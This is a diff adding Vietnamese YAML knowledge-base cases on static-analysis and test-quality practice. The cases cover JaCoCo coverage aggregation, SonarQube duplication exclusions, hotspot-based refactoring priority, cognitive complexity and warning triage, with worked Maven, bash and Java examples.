+          - **Áp dụng vào dự án Maven thực tế (PITest Mutation + Branch Coverage):**
+            ```bash
+            mvn test org.pitest:pitest-maven:mutationCoverage
+            ```
+          - **Case biên thực hành:**
+            1. Thử xóa một câu lệnh `check(...)` trong `verifyBranchAndBehavior` (chỉ gọi `charge()` mà không assert kết quả trả về) để thấy vì sao coverage vẫn giữ nguyên 100% nhưng khả năng bắt lỗi bằng mutation score sụt giảm ngay lập tức.
+            2. Trên SonarQube/JaCoCo, kiểm tra riêng metric `branch_coverage` và `new_branch_coverage` thay vì chỉ dựa vào `new_line_coverage`.
+        readmeRelated:
+          anchorList: []
+      - index: 2
+        situation: "Trong hệ thống đa module, báo cáo coverage của module thư viện không được gộp vào kết quả phân tích tổng thể; dashboard cho thấy một module gần như không được kiểm thử dù nhóm có bài test chạy đều."
+        resolve: "Sử dụng cơ chế tổng hợp báo cáo đa module (ví dụ module tổng hợp riêng dùng goal `jacoco:report-aggregate` trong Maven hoặc cấu hình `sonar.coverage.jacoco.xmlReportPaths` liệt kê/khớp wildcard tới báo cáo của tất cả các module con kể cả module chỉ chạy test chéo module), kiểm tra bảo đảm module thư viện được quét cả mã nguồn chính và tệp `.class` biên dịch tương ứng với tệp coverage."
+        knowledge: "Trong dự án đa module, nếu bài test nằm ở module A gọi mã nguồn của module B hoặc mỗi module xuất tệp báo cáo ở thư mục riêng chưa gộp, scanner ở module B sẽ không thấy dữ liệu thực thi nếu thiếu aggregate report hoặc cấu hình đúng `xmlReportPaths`."
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          - **Nguyên nhân gốc rễ:** Trong cấu trúc Maven đa module gồm `common-lib` (thư viện) và `order-service` (dịch vụ gọi `common-lib`), các test tích hợp/unit của `order-service` gọi hàm trong `common-lib`. Khi `order-service` chạy test, JaCoCo ghi dữ liệu phủ mã của `common-lib` vào `order-service/target/jacoco.exec`, nhưng `order-service/target/site/jacoco/jacoco.xml` mặc định chỉ kết xuất các class thuộc chính `order-service`. Trong khi đó `common-lib` chỉ có vài unit test nội bộ nên `common-lib/target/site/jacoco/jacoco.xml` báo coverage rất thấp (ví dụ 8%).
+          - **Phản ví dụ lỗi:** Dashboard SonarQube hiển thị `common-lib` đạt 8% coverage dù 85% các hàm trong `common-lib` được kiểm thử thường xuyên qua bộ test của `order-service` và `billing-service`.
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (Maven JaCoCo Report Aggregate)
+
+          Cấu trúc chuẩn tạo thêm một module chuyên tổng hợp báo cáo (`coverage-aggregate`) đặt ở cuối `<modules>` trong root `pom.xml`:
+
+          ```xml
+          <!-- 1. Root pom.xml -->
+          <project xmlns="http://maven.apache.org/POM/4.0.0">
+            <modelVersion>4.0.0</modelVersion>
+            <groupId>com.example</groupId>
+            <artifactId>platform-parent</artifactId>
+            <version>1.0.0</version>
+            <packaging>pom</packaging>
+
+            <modules>
+              <module>common-lib</module>
+              <module>order-service</module>
+              <!-- Module tong hop phai dat sau cac module duoc do -->
+              <module>coverage-aggregate</module>
+            </modules>
+
+            <properties>
+              <!-- Tro sonar.coverage.jacoco.xmlReportPaths ve tep aggregate -->
+              <sonar.coverage.jacoco.xmlReportPaths>
+                ${maven.multiModuleProjectDirectory}/coverage-aggregate/target/site/jacoco-aggregate/jacoco.xml
+              </sonar.coverage.jacoco.xmlReportPaths>
+            </properties>
+
+            <build>
+              <pluginManagement>
+                <plugins>
+                  <plugin>
+                    <groupId>org.jacoco</groupId>
+                    <artifactId>jacoco-maven-plugin</artifactId>
+                    <version>0.8.12</version>
+                  </plugin>
+                </plugins>
+              </pluginManagement>
+              <plugins>
+                <plugin>
+                  <groupId>org.jacoco</groupId>
+                  <artifactId>jacoco-maven-plugin</artifactId>
+                  <executions>
+                    <execution>
+                      <id>prepare-agent</id>
+                      <goals><goal>prepare-agent</goal></goals>
+                    </execution>
+                  </executions>
+                </plugin>
+              </plugins>
+            </build>
+          </project>
+          ```
+
+          ```xml
+          <!-- 2. coverage-aggregate/pom.xml -->
+          <project xmlns="http://maven.apache.org/POM/4.0.0">
+            <modelVersion>4.0.0</modelVersion>
+            <parent>
+              <groupId>com.example</groupId>
+              <artifactId>platform-parent</artifactId>
+              <version>1.0.0</version>
+            </parent>
+            <artifactId>coverage-aggregate</artifactId>
+            <packaging>pom</packaging>
+
+            <!-- Khai bao dependencies toi tat ca module can gop coverage -->
+            <dependencies>
+              <dependency>
+                <groupId>com.example</groupId>
+                <artifactId>common-lib</artifactId>
+                <version>${project.version}</version>
+              </dependency>
+              <dependency>
+                <groupId>com.example</groupId>
+                <artifactId>order-service</artifactId>
+                <version>${project.version}</version>
+              </dependency>
+            </dependencies>
+
+            <build>
+              <plugins>
+                <plugin>
+                  <groupId>org.jacoco</groupId>
+                  <artifactId>jacoco-maven-plugin</artifactId>
+                  <executions>
+                    <execution>
+                      <id>report-aggregate</id>
+                      <phase>verify</phase>
+                      <goals>
+                        <goal>report-aggregate</goal>
+                      </goals>
+                    </execution>
+                  </executions>
+                </plugin>
+              </plugins>
+            </build>
+          </project>
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Biên dịch, chạy test đa module và xác minh tệp aggregate chứa gói của `common-lib`:**
+            ```bash
+            mvn clean verify
+            grep -n "com/example/common" coverage-aggregate/target/site/jacoco-aggregate/jacoco.xml
+            mvn sonar:sonar -Dsonar.host.url=https://sonarqube.internal
+            ```
+          - **Case biên thực hành:**
+            1. Quên thêm `common-lib` vào `<dependencies>` của `coverage-aggregate/pom.xml`: xác nhận báo cáo aggregate bỏ qua `common-lib` dù `jacoco.exec` của `order-service` có chứa dữ liệu class đó.
+            2. Nếu chạy một module riêng lẻ (`mvn test -pl order-service`), dùng wildcard fallback `**/target/site/jacoco/jacoco.xml,**/target/site/jacoco-aggregate/jacoco.xml` và lưu ý rằng aggregate đầy đủ đòi hỏi chạy ở cấp root (`mvn verify`).
+        readmeRelated:
+          anchorList: []
+      - index: 3
+        situation: "Một trình tạo mã nguồn sinh hàng nghìn dòng tương tự nhau làm chỉ số duplication tăng mạnh; nhóm cần xác định phạm vi đo, loại trừ có kiểm soát và cách giữ cho kết quả phân tích vẫn phản ánh mã do con người bảo trì."
+        resolve: "Cấu hình loại trừ riêng cho các đường dẫn mã sinh tự động khỏi phạm vi đo trùng lặp (`sonar.cpd.exclusions` hoặc `sonar.exclusions` chỉ trỏ đích danh thư mục `target/generated-sources/**` hoặc gắn chú thích/header đặc thù của code generator), giữ nguyên quy tắc kiểm tra duplication cho toàn bộ mã do lập trình viên viết tay và kiểm tra quy tắc loại trừ trong review cấu hình CI để không bị lạm dụng."
+        knowledge: "Mã sinh tự động (DTO từ OpenAPI/Protobuf, MapStruct, query classes) thường lặp mẫu cấu trúc nhưng không do con người bảo trì trực tiếp; tách biệt phạm vi đo (`cpd.exclusions`) giúp chỉ số duplication phản ánh trung thực khả năng bảo trì của mã nguồn viết tay."
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          - **Nguyên nhân gốc rễ:** Công cụ sinh mã (OpenAPI Generator, Protobuf `protoc`, MapStruct hoặc jOOQ) xuất hàng chục lớp DTO/Mapper có cấu trúc getter/setter/builder lặp lại vào `target/generated-sources/**` (hoặc một package `generated`). Khi scanner không loại trừ phạm vi này khỏi bộ phát hiện trùng lặp (Copy-Paste Detector - CPD), hàng nghìn dòng mã sinh máy bị cộng dồn vào `duplicated_lines_density`.
+          - **Phản ví dụ lỗi:** Một PR chỉ thêm 2 endpoint mới vào `api-spec.yaml` làm trình sinh mã tạo ra 1.800 dòng DTO mới giống nhau về cấu trúc. Duplication trên New Code vọt lên `42%` (vượt xa ngưỡng `3%`), chặn PR dù lập trình viên không hề copy-paste dòng mã viết tay nào; ngược lại nếu dùng `sonar.exclusions=**/*generated*` quá rộng, kẻ xấu có thể đặt tên lớp viết tay có chữ `generated` để né mọi rule kiểm tra.
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (Loại trừ CPD có kiểm soát + Guard kiểm tra phạm vi)
+
+          ```properties
+          # sonar-project.properties - Chi loai tru duong dan ma sinh may khoi CPD/duplication
+          sonar.projectKey=payments-api
+          sonar.sources=src/main/java
+          sonar.tests=src/test/java
+
+          # Cach 1: Chi loai tru khoi do trung lap (van giu phan tich bug/security neu can, hoac tach rieng)
+          sonar.cpd.exclusions=target/generated-sources/**,build/generated/**,src/main/java/**/generated/model/**
+
+          # KHONG dat sonar.exclusions=**/*Dto.java vi se che khuat ma viet tay!
+          ```
+
+          ```bash
+          #!/usr/bin/env bash
+          # scripts/verify-exclusions.sh - Kiem tra trong CI de ngan lam dung exclusion qua rong
+          set -euo pipefail
+
+          PROPS_FILE="sonar-project.properties"
+          if grep -E "sonar\.(cpd\.)?exclusions=.*\*\*/\*\.(java|kt|ts)" "${PROPS_FILE}"; then
+            echo "ERROR: Phat hien wildcard loai tru qua rong bao trum ca ma viet tay!" >&2
+            exit 1
+          fi
+
+          if grep -E "sonar\.exclusions=.*src/main/java/com/" "${PROPS_FILE}"; then
+            echo "ERROR: Cam loai tru ca package nghiep vu khoi sonar.exclusions!" >&2
+            exit 1
+          fi
+
+          echo "Exclusion policy check PASSED."
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Kiểm chứng nhật ký CPD exclusions khi chạy scanner và kiểm tra policy:**
+            ```bash
+            bash scripts/verify-exclusions.sh
+            mvn sonar:sonar -Dsonar.host.url=https://sonarqube.internal -X \
+              | grep -E "CPD exclusions|Excluded sources for duplication"
+            ```
+          - **Case biên thực hành:**
+            1. Trường hợp công cụ sinh mã ghi thẳng vào `src/main/java`: cấu hình generator xuất sang `target/generated-sources/openapi` (không commit vào `src/main/java`) để tách biệt tự nhiên bằng đường dẫn thư mục chuẩn Maven/Gradle.
+            2. Kiểm thử việc dùng `sonar.cpd.exclusions` (chỉ bỏ đo trùng lặp) so với `sonar.exclusions` (bỏ toàn bộ phân tích): nếu mã sinh tự động từ đặc tả ngoài cần được quét bảo mật/serialization, ưu tiên chỉ loại trừ ở `sonar.cpd.exclusions`.
+        readmeRelated:
+          anchorList: []
+      - index: 4
+        situation: "Một lớp điều phối đơn hàng có điểm complexity tăng qua từng sprint nhưng chưa từng xuất hiện lỗi nghiêm trọng; nhóm phân vân cách dùng cảnh báo độ phức tạp để ưu tiên refactor so với các vấn đề có tác động trực tiếp."
+        resolve: "Không bắt buộc refactor mù quáng chỉ vì chỉ số complexity cao ở phần mã ổn định ít thay đổi; kết hợp dữ liệu độ phức tạp với tần suất thay đổi mã (code churn / hotspot analysis) và lịch sử lỗi: ưu tiên tách cấu trúc các lớp vừa phức tạp vừa thường xuyên phải sửa đổi (high complexity + high churn), đồng thời yêu cầu áp dụng ngưỡng complexity nghiêm ngặt cho các phương thức mới thêm vào lớp đó."
+        knowledge: "Độ phức tạp cao (Complexity) là chỉ báo rủi ro khó hiểu và dễ phát sinh lỗi khi chỉnh sửa chứ không đồng nghĩa tự thân có lỗi runtime; kết hợp complexity với tần suất thay đổi (hotspot) giúp đầu tư công sức refactor đúng chỗ có lợi tức cao nhất."
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          - **Nguyên nhân gốc rễ:** Nhóm nhìn **Complexity** một chiều (chỉ sắp xếp từ cao xuống thấp) để lên kế hoạch refactor. Một lớp ổn định nhiều năm nhưng có complexity cao (ví dụ bộ parser cũ không ai đụng vào) không tạo ra rủi ro vận hành ngay, trong khi một lớp điều phối đơn hàng (`OrderCoordinator`) vừa có complexity tăng qua từng sprint vừa phải chỉnh sửa liên tục mới là "bom nổ chậm" dễ sinh lỗi khi thêm tính năng.
+          - **Phản ví dụ lỗi:** Nếu nhóm dành 1 sprint để refactor `LegacyXmlParser.java` (complexity = 65, `churn = 0` commit trong 6 tháng qua, 0 incident) thay vì `OrderCoordinator.java` (complexity = 42 và đang tăng, `churn = 28` commits/90 ngày, có sửa đổi ở mọi tính năng mới), nhóm vừa tốn công refactor vùng mã chết vừa để mặc rủi ro hồi quy tăng dần trên lớp nóng nhất.
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (Before -> After Hotspot Prioritizer)
+
+          Chương trình Java độc lập dưới đây minh họa cách chấm điểm ưu tiên refactor kết hợp **Complexity x Churn x Defect Signal** (After) thay vì chỉ xếp hạng theo Complexity thuần túy (Before):
+
+          ```java
+          import java.util.Comparator;
+          import java.util.List;
+
+          public class HotspotPrioritizerDemo {
+
+              public record ModuleMetrics(
+                      String filePath,
+                      int cognitiveComplexity,
+                      int commitsLast90Days,
+                      int productionDefectsLast90Days,
+                      boolean touchedInCurrentSprint
+              ) {
+                  // Cong thuc Hotspot: do phuc tap * tan suat thay doi * trong so su co
+                  public double hotspotScore() {
+                      double defectMultiplier = 1.0 + (productionDefectsLast90Days * 0.5);
+                      return cognitiveComplexity * commitsLast90Days * defectMultiplier;
+                  }
+              }
+
+              // ================= BEFORE: Xep hang mu quang chi theo Complexity =================
+              static List<ModuleMetrics> prioritizeByComplexityOnly(List<ModuleMetrics> modules) {
+                  return modules.stream()
+                          .sorted(Comparator.comparingInt(ModuleMetrics::cognitiveComplexity).reversed())
+                          .toList();
+              }
+
+              // ================= AFTER: Xep hang theo Hotspot (Complexity x Churn x Incident) =================
+              static List<ModuleMetrics> prioritizeByHotspot(List<ModuleMetrics> modules) {
+                  return modules.stream()
+                          .sorted(Comparator.comparingDouble(ModuleMetrics::hotspotScore).reversed())
+                          .toList();
+              }
+
+              // Quy tac "Boy Scout" cho file nong: moi ham moi trong file dang sua phai giu complexity <= 15
+              static boolean validateNewMethodComplexity(String methodName, int methodComplexity, int maxAllowed) {
+                  return methodComplexity <= maxAllowed;
+              }
+
+              private static void check(boolean cond, String msg) {
+                  if (!cond) throw new AssertionError(msg);
+              }
+
+              public static void main(String[] args) {
+                  List<ModuleMetrics> codebase = List.of(
+                          new ModuleMetrics("LegacyXmlParser.java", 70, 0, 0, false),
+                          new ModuleMetrics("StaticTaxTable.java", 55, 1, 0, false),
+                          new ModuleMetrics("OrderCoordinator.java", 44, 28, 1, true),
+                          new ModuleMetrics("ShippingEstimator.java", 32, 16, 0, true)
+                  );
+
+                  // Before: LegacyXmlParser dung #1 du 0 lan sua doi trong 90 ngay!
+                  List<ModuleMetrics> naiveTop = prioritizeByComplexityOnly(codebase);
+                  check("LegacyXmlParser.java".equals(naiveTop.get(0).filePath()),
+                          "Before phai minh hoa viec chon nham file khong thay doi");
+
+                  // After: OrderCoordinator dung #1 vi vua phuc tap vua thay doi lien tuc (Hotspot)
+                  List<ModuleMetrics> hotspotTop = prioritizeByHotspot(codebase);
+                  check("OrderCoordinator.java".equals(hotspotTop.get(0).filePath()),
+                          "Hotspot #1 phai la OrderCoordinator.java, nhan duoc: " + hotspotTop.get(0));
+                  check("ShippingEstimator.java".equals(hotspotTop.get(1).filePath()),
+                          "Hotspot #2 phai la ShippingEstimator.java, nhan duoc: " + hotspotTop.get(1));
+                  check(hotspotTop.get(3).hotspotScore() == 0.0,
+                          "File khong thay doi (churn=0) phai co diem uu tien = 0");
+
+                  // Kiem tra nguong tren New Code cho ham moi them vao OrderCoordinator
+                  check(!validateNewMethodComplexity("coordinateBulkOrder", 22, 15),
+                          "Ham moi co complexity 22 phai bi tu choi (> 15)");
+                  check(validateNewMethodComplexity("applyCoupon", 8, 15),
+                          "Ham moi co complexity 8 phai dat chuan");
+
+                  System.out.println("HotspotPrioritizerDemo PASSED: Top1=" + hotspotTop.get(0).filePath()
+                          + " (score=" + hotspotTop.get(0).hotspotScore() + ")");
+              }
+          }
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Biên dịch chương trình xếp hạng Hotspot và trích xuất dữ liệu Git churn thực tế:**
+            ```bash
+            javac HotspotPrioritizerDemo.java && java HotspotPrioritizerDemo
+            git log --since="90 days ago" --name-only --pretty=format: -- "src/main/java/*.java" \
+              | grep -v '^$' | sort | uniq -c | sort -rn | head -n 15
+            ```
+          - **Case biên thực hành:**
+            1. Thử tình huống `OrderCoordinator` có `productionDefectsLast90Days = 0` nhưng `commitsLast90Days = 30`: xác minh nó vẫn đứng đầu bảng Hotspot vì rủi ro nằm ở tốc độ chỉnh sửa sắp tới, không đợi tới khi nổ bug mới refactor.
+            2. Đối với `LegacyXmlParser.java` (`churn = 0`), chỉ thực hiện refactor khi có yêu cầu nghiệp vụ phải chạm vào nó (áp dụng *Clean as You Code*).
+        readmeRelated:
+          anchorList: []
+      - index: 5
+        situation: "Trong quá trình thêm chiết khấu, một phương thức được tách thành nhiều hàm nhỏ khiến cyclomatic complexity giảm nhưng người đọc vẫn khó theo dõi chuỗi điều kiện; nhóm cần chọn bằng chứng thích hợp để đánh giá tính dễ hiểu."
+        resolve: "Sử dụng chỉ số Cognitive Complexity (độ phức tạp nhận thức) làm thước đo chính cho tính dễ hiểu của luồng điều khiển (vì nó phạt mạnh các cấu trúc lồng nhau sâu, rẽ nhánh đệ quy, ngắt mạch logic) kết hợp nhận xét trực tiếp từ code review đồng nghiệp về cấu trúc đặt tên hàm và tính mạch lạc của mô hình chiết khấu (ví dụ dùng Strategy/Rule table) thay vì chỉ tối ưu Cyclomatic Complexity bằng cách cắt vụn hàm cơ học."
+        knowledge: "Cyclomatic Complexity đếm số đường đi độc lập về mặt toán học nên có thể giảm giả tạo khi tách nhỏ hàm nhưng vẫn giữ sự rắc rối luồng đọc; Cognitive Complexity được thiết kế để phản ánh đúng gánh nặng đọc hiểu của con người."
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          - **Nguyên nhân gốc rễ:** **Cyclomatic Complexity** được định nghĩa từ lý thuyết đồ thị (`E - N + 2P`, hay `1 + số điểm rẽ nhánh` trong một hàm). Khi lập trình viên cắt một hàm chiết khấu rối rắm thành 4 hàm nhỏ nối tiếp nhau (`step1`, `step2`, `step3`, `step4`) mà mỗi hàm vẫn chứa `if/else` lồng sâu, chỉ số Cyclomatic Complexity trên từng hàm giảm xuống (ví dụ từ 12 xuống 3), nhưng người đọc phải nhảy qua 4 thân hàm và ghép trạng thái trong đầu — thậm chí còn khó hiểu hơn.
+          - **Phản ví dụ lỗi:** Một phương thức kiểm tra chiết khấu tách thành `applyTierDiscount()` + `adjustSeasonalBonus()` + `capMaximumDiscount()` với các biến cờ truyền qua lại đạt `Cyclomatic Complexity <= 4` ở mỗi hàm, nhưng có 3 tầng lồng nhau và kết hợp `&& / ||` phức tạp; khi thêm chính sách giảm giá mới, hai reviewer hiểu sai điều kiện ưu đãi VIP và để lọt lỗi tính chiết khấu kép.
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (Before -> After Java Demo)
+
+          Chương trình minh họa việc tách hàm cơ học để đánh lừa Cyclomatic Complexity (Before) so với cấu trúc **Rule Table / Early-Return Flat Pipeline** vừa có **Cognitive Complexity** rất thấp vừa minh bạch trong code review (After):
+
+          ```java
+          import java.util.List;
+
+          public class CognitiveVsCyclomaticDemo {
+
+              public record OrderContext(String tier, boolean seasonalPromo, int itemCount, long subtotal) {}
+
+              // ================= BEFORE: Tach ham nho de ha Cyclomatic Complexity nhung van kho doc =================
+              static long legacyCalculateDiscount(OrderContext ctx) {
+                  long base = computeBase(ctx);
+                  return adjustForPromoAndCap(ctx, base);
+              }
+
+              private static long computeBase(OrderContext ctx) {
+                  if (ctx.tier() != null) {
+                      if ("VIP".equals(ctx.tier())) {
+                          if (ctx.itemCount() >= 5) {
+                              return Math.round(ctx.subtotal() * 0.20);
+                          } else {
+                              return Math.round(ctx.subtotal() * 0.12);
+                          }
+                      } else if ("MEMBER".equals(ctx.tier()) && ctx.itemCount() >= 3) {
+                          return Math.round(ctx.subtotal() * 0.08);
+                      }
+                  }
+                  return 0;
+              }
+
+              private static long adjustForPromoAndCap(OrderContext ctx, long base) {
+                  long result = base;
+                  if (ctx.seasonalPromo()) {
+                      if (base == 0 || "MEMBER".equals(ctx.tier())) {
+                          result += Math.round(ctx.subtotal() * 0.05);
+                      }
+                  }
+                  long cap = Math.round(ctx.subtotal() * 0.25);
+                  return Math.min(result, cap);
+              }
+
+              // ================= AFTER: Mo hinh Rule Table phang + Cognitive Complexity thap =================
+              @FunctionalInterface
+              interface DiscountPolicy {
+                  long compute(OrderContext ctx);
+              }
+
+              // Moi rule doc lap, khong long nhau sau, de kiem chung trong code review
+              private static final List<DiscountPolicy> POLICIES = List.of(
+                      ctx -> ("VIP".equals(ctx.tier()) && ctx.itemCount() >= 5) ? pct(ctx.subtotal(), 20) : 0,
+                      ctx -> ("VIP".equals(ctx.tier()) && ctx.itemCount() < 5) ? pct(ctx.subtotal(), 12) : 0,
+                      ctx -> ("MEMBER".equals(ctx.tier()) && ctx.itemCount() >= 3) ? pct(ctx.subtotal(), 8) : 0
+              );
+
+              static long cleanCalculateDiscount(OrderContext ctx) {
+                  if (ctx.subtotal() <= 0) {
+                      return 0; // Guard clause phang (khong tang do sau long nhau)
+                  }
+                  long base = 0;
+                  for (DiscountPolicy policy : POLICIES) {
+                      long candidate = policy.compute(ctx);
+                      if (candidate > base) {
+                          base = candidate;
+                      }
+                  }
+                  boolean eligibleForSeasonal = ctx.seasonalPromo() && (base == 0 || "MEMBER".equals(ctx.tier()));
+                  long total = eligibleForSeasonal ? base + pct(ctx.subtotal(), 5) : base;
+                  return Math.min(total, pct(ctx.subtotal(), 25));
+              }
+
+              private static long pct(long amount, int percent) {
+                  return Math.round(amount * (percent / 100.0));
+              }
+
+              private static void check(boolean cond, String msg) {
+                  if (!cond) throw new AssertionError(msg);
+              }
+
+              public static void main(String[] args) {
+                  List<OrderContext> samples = List.of(
+                          new OrderContext("VIP", true, 6, 1000),
+                          new OrderContext("VIP", true, 2, 1000),
+                          new OrderContext("MEMBER", true, 4, 1000),
+                          new OrderContext("GUEST", true, 1, 1000),
+                          new OrderContext(null, true, 1, 1000)
+                  );
+
+                  // Bao dam hanh vi nghiep vu giong nhau 100% nhung Cognitive Complexity giam manh
+                  for (OrderContext ctx : samples) {
+                      long legacy = legacyCalculateDiscount(ctx);
+                      long clean = cleanCalculateDiscount(ctx);
+                      check(legacy == clean, "Ket qua khac nhau voi " + ctx + ": legacy=" + legacy + ", clean=" + clean);
+                  }
+                  check(cleanCalculateDiscount(samples.get(0)) == 200, "VIP >=5 phai duoc 200");
+                  check(cleanCalculateDiscount(samples.get(2)) == 130, "MEMBER + promo phai duoc 130");
+                  System.out.println("CognitiveVsCyclomaticDemo PASSED: Rule table preserves exact behavior with flat flow.");
+              }
+          }
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Biên dịch và kiểm chứng tính tương đương hành vi:**
+            ```bash
+            javac CognitiveVsCyclomaticDemo.java && java CognitiveVsCyclomaticDemo
+            ```
+          - **Kiểm chứng bằng chứng độ phức tạp trên máy chủ phân tích:**
+            Bật rule **Cognitive Complexity of methods should not be too high** (ví dụ SonarQube `java:S3776` với ngưỡng mặc định `15`) thay vì chỉ theo dõi Cyclomatic Complexity, và kiểm tra giá trị `cognitive_complexity` trên PR qua API `/api/measures/component?metricKeys=cognitive_complexity,complexity`.
+          - **Case biên thực hành:**
+            1. Thử thêm một chính sách chiết khấu mới (`"PARTNER"` giảm `15%` khi `itemCount >= 10`): quan sát trong `POLICIES` bạn chỉ cần thêm 1 dòng quy tắc độc lập mà không làm tăng mức lồng `if/else`.
+            2. Ghi nhận thêm bằng chứng định tính trong PR checklist: nếu 2 reviewer cần > 5 phút để giải thích luồng `if/else` của 1 hàm mới, bắt buộc refactor dù Cyclomatic Complexity dưới ngưỡng.
+        readmeRelated:
+          anchorList: []
+  - groupID: 3
+    groupName: "Phân loại cảnh báo và quản trị ngoại lệ"
+    cases:
+      - index: 0
+        situation: "Một rule phân tích báo lỗi tiềm ẩn ở đoạn xử lý ngày tháng nhưng người phụ trách cho rằng chỉ có thể xảy ra với dữ liệu không hợp lệ; buổi phân loại cần cân nhắc khả năng xuất hiện, tác động và bằng chứng."
+        resolve: "Thực hiện triage theo bằng chứng cụ thể: kiểm tra xem dữ liệu đầu vào đoạn xử lý ngày tháng đã được xác thực chặt chẽ ở ranh giới hệ thống (API/DB constraint) hay chưa; nếu dữ liệu bất thường vẫn có thể lọt vào (qua file import, API ngoài hoặc null), bắt buộc sửa mã hoặc bổ sung kiểm tra phòng thủ kèm unit test chứng minh; chỉ chấp nhận rủi ro hoặc đóng cảnh báo nếu có bằng chứng bất biến rõ ràng ở tầng gọi."
+        knowledge: "Phân tích tĩnh đánh giá hành vi cục bộ trong phạm vi hàm/lớp và không luôn chứng minh được các bất biến xuyên toàn hệ thống; quyết định sửa hay chấp nhận cảnh báo phải dựa trên xác minh biên dữ liệu đầu vào và mức độ tác động khi xảy ra."
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          - **Nguyên nhân gốc rễ:** Công cụ phân tích tĩnh đánh dấu cảnh báo tiềm ẩn (ví dụ truy cập biến ngày `billingDate` có thể `null` hoặc `LocalDate.parse` với `ResolverStyle.LENIENT` / không bắt `DateTimeParseException`). Người phụ trách giả định "UI đã chọn ngày từ date-picker nên không bao giờ sai", nhưng thực tế hàm dịch vụ còn được gọi bởi batch import CSV và webhook đối tác.
+          - **Phản ví dụ lỗi:** Khi đối tác gửi payload `"2026-02-30"` hoặc thiếu trường `billingDate = null`, hệ thống ném `NullPointerException` / `DateTimeParseException` chưa được bắt, làm sập cả lô xử lý 5.000 hóa đơn dù cảnh báo này từng bị đề nghị bỏ qua vì "không thể xảy ra".
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (Before -> After Java Triage Demo)
+
+          Chương trình minh họa quá trình kiểm chứng bằng chứng ở ranh giới dữ liệu: phản ví dụ lỗi từ nguồn ngoài (Before) và cách xử lý phòng thủ kèm hợp đồng lỗi tường minh (After):
+
+          ```java
+          import java.time.LocalDate;
+          import java.time.format.DateTimeFormatter;
+          import java.time.format.DateTimeParseException;
+          import java.time.format.ResolverStyle;
+
+          public class DateBoundaryTriageDemo {
+
+              // ================= BEFORE: Gia dinh du lieu luon hop le tu caller =================
+              static LocalDate legacyParseBillingDate(String rawDate) {
+                  // Rule tinh canh bao NPE / unhandled parse error nhung dev dinh bo qua
+                  return LocalDate.parse(rawDate.trim());
+              }
+
+              // ================= AFTER: Xac minh bien nghiem ngat (STRICT) + ket qua loi tuong minh =================
+              private static final DateTimeFormatter STRICT_ISO_DATE =
+                      DateTimeFormatter.ofPattern("uuuu-MM-dd").withResolverStyle(ResolverStyle.STRICT);
+
+              public sealed interface ParseOutcome permits ParseOutcome.Valid, ParseOutcome.Invalid {
+                  record Valid(LocalDate date) implements ParseOutcome {}
+                  record Invalid(String rawInput, String reason) implements ParseOutcome {}
+              }
+
+              static ParseOutcome safeParseBillingDate(String rawDate) {
+                  if (rawDate == null || rawDate.isBlank()) {
+                      return new ParseOutcome.Invalid(String.valueOf(rawDate), "Thieu ngay thanh toan");
+                  }
+                  String normalized = rawDate.trim();
+                  try {
+                      // ResolverStyle.STRICT tu choi 2026-02-30 thay vi tu don ve 2026-02-28
+                      return new ParseOutcome.Valid(LocalDate.parse(normalized, STRICT_ISO_DATE));
+                  } catch (DateTimeParseException ex) {
+                      return new ParseOutcome.Invalid(normalized, "Dinh dang hoac lich khong hop le: " + ex.getMessage());
+                  }
+              }
+
+              private static void check(boolean cond, String msg) {
+                  if (!cond) throw new AssertionError(msg);
+              }
+
+              public static void main(String[] args) {
+                  // Phan vi du Before: du lieu ngoai null hoac ngay sai lam sap luong xu ly
+                  boolean crashedOnNull = false;
+                  try {
+                      legacyParseBillingDate(null);
+                  } catch (NullPointerException expected) {
+                      crashedOnNull = true;
+                  }
+                  check(crashedOnNull, "Before phai minh hoa crash NPE khi input null");
+
+                  // After: kiem chung du lieu hop le, ngay 29/02 nam khong nhuan, va null
+                  check(safeParseBillingDate(" 2026-03-15 ") instanceof ParseOutcome.Valid v
+                          && v.date().equals(LocalDate.of(2026, 3, 15)), "Ngay hop le phai parse thanh cong");
+
+                  check(safeParseBillingDate("2026-02-30") instanceof ParseOutcome.Invalid,
+                          "2026-02-30 phai bi tu choi o bien du lieu");
+                  check(safeParseBillingDate("2025-02-29") instanceof ParseOutcome.Invalid,
+                          "2025 khong phai nam nhuan, 2025-02-29 phai bi tu choi");
+                  check(safeParseBillingDate(null) instanceof ParseOutcome.Invalid,
+                          "Input null phai tra ve ket qua Invalid co kiem soat");
+
+                  System.out.println("DateBoundaryTriageDemo PASSED");
+              }
+          }
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Biên dịch và chạy unit test kiểm chứng biên dữ liệu:**
+            ```bash
+            javac DateBoundaryTriageDemo.java && java DateBoundaryTriageDemo
+            ```
+          - **Checklist bằng chứng khi triage cảnh báo tương tự:**
+            1. Tìm mọi call-site (`grep` hoặc IDE Call Hierarchy): nếu có ít nhất 1 nguồn dữ liệu chưa qua `@Valid` / DB `NOT NULL` / schema validator, **bắt buộc sửa mã** (không được đóng `Won't Fix`).
+            2. Thử thêm case biên `"2024-02-29"` (năm nhuận hợp lệ) và `"2026-13-01"` để bảo đảm `STRICT_ISO_DATE` phân biệt chính xác giữa năm nhuận và tháng sai.
+        readmeRelated:
+          anchorList: []
+      - index: 1
+        situation: "Báo cáo chất lượng gộp lỗi lập trình, lỗ hổng bảo mật và điểm cần người kiểm tra bảo mật vào một danh sách; nhóm review liên tục hiểu nhầm mọi cảnh báo là lỗ hổng đã được xác nhận."
